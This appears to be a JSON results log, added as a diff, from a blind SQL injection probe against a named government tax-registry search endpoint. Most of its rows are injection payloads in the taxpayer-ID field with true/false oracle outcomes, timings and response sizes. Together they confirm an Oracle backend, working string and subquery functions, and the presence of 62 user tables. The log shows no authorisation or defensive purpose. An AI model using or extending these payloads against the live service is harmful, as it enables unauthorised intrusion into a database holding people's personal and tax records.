@@ -1,0 +1,203 @@
+{
+ "generatedAt": "2026-12-20T09:28:17Z",
+ "target": "https://grp.nalog.gov.by/findPerson/dispatch/SearchDataAction",
+ "method": "GWT-RPC, поле УНП (14-е значение DTO Search)",
+ "oracle": {
+  "true": "//OK[...] — условие истинно",
+  "false": "//EX[...] ActionException — условие ложно"
+ },
+ "rows": [
+  {
+   "label": "baseline: несуществующий УНП",
+   "payload": "111111111",
+   "expected": "ложь",
+   "observed": "ложь",
+   "seconds": 0.59,
+   "bytes": 153
+  },
+  {
+   "label": "базовый шаблон: закрываем кавычку комментарием",
+   "payload": "x' OR 1=1 --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.28,
+   "bytes": 107
+  },
+  {
+   "label": "условие с '1'='1' (связывается с фильтром ФИО)",
+   "payload": "x' OR '1'='1",
+   "expected": "ложь",
+   "observed": "ложь",
+   "seconds": 2.47,
+   "bytes": 153
+  },
+  {
+   "label": "числовой OR без кавычек",
+   "payload": "x' OR 1=1 OR '1'='1",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.3,
+   "bytes": 107
+  },
+  {
+   "label": "AND вместо OR",
+   "payload": "x' AND '1'='1",
+   "expected": "ложь",
+   "observed": "ложь",
+   "seconds": 0.58,
+   "bytes": 153
+  },
+  {
+   "label": "непарная кавычка",
+   "payload": "x' OR 1=1'",
+   "expected": "ошибка",
+   "observed": "ложь",
+   "seconds": 0.58,
+   "bytes": 153
+  },
+  {
+   "label": "подзапрос dual = 1",
+   "payload": "x' OR (SELECT 1 FROM dual)=1 --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.75,
+   "bytes": 107
+  },
+  {
+   "label": "подзапрос dual = 2",
+   "payload": "x' OR (SELECT 1 FROM dual)=2 --",
+   "expected": "ложь",
+   "observed": "ложь",
+   "seconds": 1.71,
+   "bytes": 153
+  },
+  {
+   "label": "COUNT(*) из dual = 1",
+   "payload": "x' OR (SELECT COUNT(*) FROM dual)=1 --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.76,
+   "bytes": 107
+  },
+  {
+   "label": "оператор > отброшен",
+   "payload": "x' OR 1>0 OR '1'='1",
+   "expected": "ошибка",
+   "observed": "ложь",
+   "seconds": 0.57,
+   "bytes": 154
+  },
+  {
+   "label": "оператор >= отброшен",
+   "payload": "x' OR 1>=1 OR '1'='1",
+   "expected": "ошибка",
+   "observed": "ложь",
+   "seconds": 0.57,
+   "bytes": 154
+  },
+  {
+   "label": "оператор < отброшен",
+   "payload": "x' OR 1<2 OR '1'='1",
+   "expected": "ошибка",
+   "observed": "ложь",
+   "seconds": 0.56,
+   "bytes": 154
+  },
+  {
+   "label": "конкатенация || отброшена",
+   "payload": "x' OR 'a'||'b'='ab'",
+   "expected": "ошибка",
+   "observed": "ошибка сервера",
+   "seconds": 0.58,
+   "bytes": 57
+  },
+  {
+   "label": "точка с запятой отброшена",
+   "payload": "x' OR 1=1; OR '1'='1",
+   "expected": "ошибка",
+   "observed": "ложь",
+   "seconds": 0.56,
+   "bytes": 153
+  },
+  {
+   "label": "IN со списком",
+   "payload": "x' OR 2 IN (2) --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.3,
+   "bytes": 107
+  },
+  {
+   "label": "IN со списком (нет)",
+   "payload": "x' OR 2 IN (3) --",
+   "expected": "ложь",
+   "observed": "ложь",
+   "seconds": 0.58,
+   "bytes": 153
+  },
+  {
+   "label": "SUBSTR работает",
+   "payload": "x' OR SUBSTR('abc',1,1)='a' --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.3,
+   "bytes": 107
+  },
+  {
+   "label": "ASCII работает",
+   "payload": "x' OR ASCII('A')=65 --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.31,
+   "bytes": 107
+  },
+  {
+   "label": "LENGTH работает",
+   "payload": "x' OR LENGTH('a')=1 --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.31,
+   "bytes": 107
+  },
+  {
+   "label": "BETWEEN работает",
+   "payload": "x' OR 1 BETWEEN 0 AND 2 --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.31,
+   "bytes": 107
+  },
+  {
+   "label": "LIKE работает",
+   "payload": "x' OR 'a' LIKE 'a' --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.28,
+   "bytes": 107
+  },
+  {
+   "label": "ROWNUM доступен",
+   "payload": "x' OR (SELECT 1 FROM dual WHERE ROWNUM=1)=1 --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.75,
+   "bytes": 107
+  },
+  {
+   "label": "SYS_CONTEXT доступен",
+   "payload": "x' OR SYS_CONTEXT('USERENV','CURRENT_SCHEMA') IS NOT NULL --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.58,
+   "bytes": 107
+  },
+  {
+   "label": "USER_TABLES доступен (62 таблицы)",
+   "payload": "x' OR (SELECT COUNT(*) FROM USER_TABLES) IN (62) --",
+   "expected": "истина",
+   "observed": "истина",
+   "seconds": 1.86,
+   "bytes": 107
+  }
+ ]
+}
